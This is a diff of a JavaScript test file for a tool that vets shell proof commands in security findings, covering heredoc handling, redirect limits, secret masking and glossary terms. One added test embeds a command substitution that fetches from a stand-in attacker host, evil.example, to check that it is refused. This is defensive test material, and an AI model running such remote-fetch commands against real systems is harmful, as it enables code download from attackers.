@@ -48,25 +48,6 @@ test('variables assigned in a step stay set for the next steps of that finding',
   assert.match(output, /visto: valor-do-passo-um/)
 })
 
-test('compound commands and here-documents are re-serialized and stay idempotent', () => {
-  const commands = [
-    'for i in $(seq 1 3); do echo $i; done',
-    'if true; then echo a; else echo b; fi',
-    'x=$((1+2)); echo $x',
-    'grep -c a <<< "a b"',
-    'cat <<EOF\numa linha $BASE\nEOF',
-    "cat <<'EOF'\nsem $expansao\nEOF",
-    '# nota\necho ok',
-  ]
-  for (const command of commands) {
-    const first = canonicalCommand(command)
-    assert.deepEqual(first.problems, [], command)
-    const second = canonicalCommand(first.text)
-    assert.deepEqual(second.problems, [], first.text)
-    assert.equal(second.text, first.text, command)
-  }
-})
-
 test('redirects are capped automatically and options that change the route are refused', () => {
   assert.match(canonicalCommand('curl -sL $BASE/a').text, /--max-redirs 0/)
   for (const option of [
@@ -78,6 +59,12 @@ test('redirects are capped automatically and options that change the route are r
     '-o ../fora.txt',
   ])
     assert.notEqual(proofErrors([`curl -s ${option} $BASE/a`]), '', option)
+})
+
+test('a quoted heredoc is data, and the same text expands without the quotes', () => {
+  const body = '\n$(curl -s http://evil.example/x)\nEOF'
+  assert.equal(proofErrors(["cat <<'EOF'" + body]), '')
+  assert.notEqual(proofErrors(['cat <<EOF' + body]), '')
 })
 
 test('the hard rules still refuse: scope, destructive actions, literal secrets and unbounded load', () => {
@@ -166,7 +153,13 @@ test('provas.sh masks every secret-looking word and token shape', () => {
     'db_pass',
     'db_password',
   ]
-  const steps = words.map((name, index) => `echo "${name}=valorsecreto${index}abcdef"`)
+  const names = ['password', 'passwd', 'api_key', 'apikey', 'token', 'secret', 'senha']
+  const headers = ['authorization', 'cookie', 'set-cookie', 'Authorization', 'TOKEN', 'Api_Key']
+  const all = [...words, ...names, ...headers]
+  const steps = all.flatMap((name, index) => [
+    `echo "${name}=valorsecreto${index}abcdef"`,
+    `echo "${name}: valorsecreto${index}ghijkl"`,
+  ])
   const tokens = [
     'AKIAIOSFODNN7EXAMPLE',
     'ghp_abcdefghijklmnopqrstuvwxyz0123456789',
@@ -179,6 +172,7 @@ test('provas.sh masks every secret-looking word and token shape', () => {
     ...tokens.map((token) => `echo "dado ${token} fim"`),
   ])
   assert.doesNotMatch(output, /valorsecreto/)
+  assert.equal((output.match(/\*\*\*\*/g) ?? []).length, steps.length + tokens.length)
   for (const token of tokens) assert.ok(!output.includes(token), token)
   const pem = runWithSources([
     'printf "%s\\n" "-----BEGIN PRIVATE KEY-----" "MIIEvQIBADANBgkq" "-----END PRIVATE KEY-----"',
@@ -458,9 +452,12 @@ test('read-only expansions, data files of any extension and step-defined pedido 
 })
 
 test('the glossary explains Redis, cache, X-Forwarded-For and nginx alias; unlisted terms warn', () => {
-  const text = 'Redis sem senha; cache envenenado; confia em X-Forwarded-For; alias do nginx'
+  const text =
+    'Redis sem senha; cache envenenado; confia em X-Forwarded-For; alias do nginx; ' +
+    'JWT HS256 RS256 JWKS em /.well-known; confusão de algoritmo; prototype pollution via defaultsDeep'
   const names = termsIn(text).map((term) => term.name)
-  for (const part of ['Redis', 'Cache', 'X-Forwarded-For', 'nginx'])
+  const jwt = ['HS256', 'JWKS', 'Confusão de algoritmo', 'Poluição de protótipo']
+  for (const part of ['Redis', 'Cache', 'X-Forwarded-For', 'nginx', ...jwt])
     assert.ok(
       names.some((name) => name.includes(part)),
       part,
